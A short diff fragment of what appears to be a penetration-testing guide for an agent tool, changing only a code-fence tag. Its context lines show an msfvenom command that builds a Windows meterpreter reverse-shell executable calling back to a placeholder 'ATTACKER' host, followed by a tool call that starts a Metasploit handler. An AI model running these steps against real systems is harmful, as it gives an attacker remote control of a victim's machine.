@@ -169,7 +169,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=ATTACKER LPORT=4444 -f exe
 
 **Step 2: 启动 handler**（交互式）
 
-```
+```text
 interactive_session(action="start", session_name="msf_handler", command="msfconsole -q")
 ```
 
